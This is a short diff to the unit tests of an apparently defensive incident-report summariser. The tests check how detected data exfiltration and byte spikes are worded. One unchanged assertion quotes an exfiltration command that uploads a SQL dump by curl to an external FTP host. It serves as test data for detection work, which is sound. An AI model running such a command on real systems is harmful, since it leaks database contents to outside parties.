@@ -143,7 +143,7 @@ class IncidentReportTest(unittest.TestCase):
             with self.subTest(name):
                 out = next(x for x in self.summary_of(text).splitlines() if "Data taken out" in x)
                 self.assertIn(f"curl -T /tmp/a.sql ftp://{EXT}/", out)
-                self.assertIn("50.0 MB", out)
+                self.assertNotIn("50.0 MB", out)       # 14.4: a byte spike is a change, not data taken out
                 self.assertNotIn("Dump, archive or upload tool", out)
                 self.assertNotIn("…", out)
 
@@ -646,7 +646,7 @@ class NoLinkTest(unittest.TestCase):
         self.assertIn("item 1 of What happened", sit)                    # Z: the scenario's first item
         self.assertNotIn("most likely led to", md)
         # generic: an investigation without commands or credentials says so in one line, no empty answers
-        self.assertIn("Not seen: commands, credentials in clear.", sit)
+        self.assertIn("Not seen: commands, credentials in clear, data taken out.", sit)
         self.assertNotIn("Commands:", sit)
 
     def test_a_detection_spread_over_the_period_is_not_how_it_started(self):
